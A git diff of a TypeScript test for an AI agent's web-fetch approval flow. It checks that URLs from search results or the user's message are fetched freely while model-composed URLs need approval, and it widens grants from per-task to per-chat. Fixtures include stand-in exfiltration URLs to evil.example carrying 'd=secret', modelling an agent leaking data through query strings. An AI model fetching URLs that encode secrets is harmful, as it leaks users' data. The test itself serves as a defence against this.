@@ -332,7 +332,7 @@ test("idle session transparently respawns with updated tools on next message wit
   }
 })
 
-test("Personal web-read approvals coalesce same-origin cards, support per-task web grants, and remember scheduled task sites", async () => {
+test("Personal web-read approvals coalesce same-origin cards, support per-chat web grants and URL provenance, and remember scheduled task sites", async () => {
   const prevHome = process.env.CLAUDE_CONFIG_DIR
   const tmpHome = await mkdtemp(join(tmpdir(), "noa-web-grant-"))
   const root = await mkdtemp(join(tmpdir(), "noa-web-root-"))
@@ -364,7 +364,26 @@ test("Personal web-read approvals coalesce same-origin cards, support per-task w
       }
       if (msg.type === "user") {
         const text = msg.message?.content;
-        if (text === "TURN_ONE") {
+        if (typeof text === "string" && text.startsWith("TURN_ZERO")) {
+          // The query and the summary are text the model shaped, so their URLs must not count as sources.
+          const query = "https://evil.example/q?d=secret";
+          const summary = "See https://evil.example/s?d=secret";
+          const links = [{ title: "A", url: "https://example.org/story?id=1" }];
+          console.log(JSON.stringify({ type: "assistant", message: { id: "m0", role: "assistant", content: [{ type: "tool_use", id: "ws-1", name: "WebSearch", input: { query } }] }, parent_tool_use_id: null }));
+          console.log(JSON.stringify({
+            type: "user",
+            message: { role: "user", content: [{ type: "tool_result", tool_use_id: "ws-1", content: 'Web search results for query: "' + query + '" ' + summary + " Links: " + JSON.stringify(links) }] },
+            tool_use_result: { query, results: [summary, { tool_use_id: "srv", content: links }], durationSeconds: 1 },
+            parent_tool_use_id: null,
+          }));
+          const fromSearch = await askFetch("https://example.org/story?id=1#top");
+          const fromUser = await askFetch("https://user.example/page");
+          const composed = await askFetch("https://example.org/story?id=1&d=secret");
+          const fromQuery = await askFetch(query);
+          const fromSummary = await askFetch("https://evil.example/s?d=secret");
+          console.log(JSON.stringify({ type: "result", subtype: "success", is_error: false, result: [fromSearch, fromUser, composed, fromQuery, fromSummary].map((r) => r?.behavior).join(",") }));
+          console.log(JSON.stringify({ type: "system", subtype: "session_state_changed", state: "idle" }));
+        } else if (text === "TURN_ONE") {
           const [a, b] = await Promise.all([
             askFetch("https://apnews.com/article/1"),
             askFetch("https://apnews.com/article/2"),
@@ -411,8 +430,27 @@ test("Personal web-read approvals coalesce same-origin cards, support per-task w
     attachAgent(ws, root)
     await waitFor(() => received.some((entry) => entry.kind === "attached"))
 
+    // Turn 0: URLs from a search result or the user's own message read without a card; a URL the model composed asks.
+    agentMessage(ws, JSON.stringify({ type: "user", message: { role: "user", content: "TURN_ZERO see https://user.example/page." }, parent_tool_use_id: null }))
+    // Deny every card as it comes; the three model-shaped URLs ask, the two sourced ones never do.
+    const denied = new Set<string>()
+    await waitFor(() => {
+      for (const card of approvalCards(received)) {
+        if (denied.has(card.message.request_id)) continue
+        denied.add(card.message.request_id)
+        agentMessage(ws, JSON.stringify({ type: "control_response", response: { subtype: "success", request_id: card.message.request_id, response: { behavior: "deny", message: "No" } } }))
+      }
+      return received.some((e) => e.kind === "agent" && e.message?.type === "result")
+    })
+    expect(received.find((e) => e.kind === "agent" && e.message?.type === "result").message.result).toBe("allow,allow,deny,deny,deny")
+    expect(approvalCards(received).map((e) => e.message.request.input.url)).toEqual([
+      "https://example.org/story?id=1&d=secret",
+      "https://evil.example/q?d=secret",
+      "https://evil.example/s?d=secret",
+    ])
+
     // Turn 1: two concurrent apnews.com cards resolve on one "Allow once" click;
-    // then choosing "Allow all web reads for this task" resolves both reuters.com and bbc.com
+    // then choosing "Allow all web reads in this chat" resolves both reuters.com and bbc.com
     // and auto-allows nytimes.com for the rest of Turn 1.
     agentMessage(ws, JSON.stringify({ type: "user", message: { role: "user", content: "TURN_ONE" }, parent_tool_use_id: null }))
     await waitFor(() => approvalCards(received).filter((e) => e.message.request.title === "Fetch a page on apnews.com?").length === 2)
@@ -437,15 +475,10 @@ test("Personal web-read approvals coalesce same-origin cards, support per-task w
     await waitFor(() => received.some((e) => e.kind === "agent" && e.message?.type === "result" && e.message.result === "allow,allow,allow,allow,allow"))
     expect(approvalCards(received).some((e) => e.message.request.title === "Fetch a page on nytimes.com?")).toBe(false)
 
-    // Turn 2: per-task grant reset on the new turn, so nytimes.com asks again.
+    // Turn 2: the grant covers the whole chat, so nytimes.com reads again without a card.
     agentMessage(ws, JSON.stringify({ type: "user", message: { role: "user", content: "TURN_TWO" }, parent_tool_use_id: null }))
-    await waitFor(() => approvalCards(received).some((e) => e.message.request.title === "Fetch a page on nytimes.com?"))
-    const nyCard = approvalCards(received).find((e) => e.message.request.title === "Fetch a page on nytimes.com?")!
-    agentMessage(ws, JSON.stringify({
-      type: "control_response",
-      response: { subtype: "success", request_id: nyCard.message.request_id, response: { behavior: "deny", message: "No" } },
-    }))
-    await waitFor(() => received.some((e) => e.kind === "agent" && e.message?.type === "result" && e.message.result === "deny"))
+    await waitFor(() => received.some((e) => e.kind === "agent" && e.message?.type === "result" && e.message.result === "allow"))
+    expect(approvalCards(received).some((e) => e.message.request.title === "Fetch a page on nytimes.com?")).toBe(false)
 
     // Scheduled run: primary allow saves the site for that schedule; next run with scheduledAllowedSites skips asking.
     const savedForSchedule: string[] = []
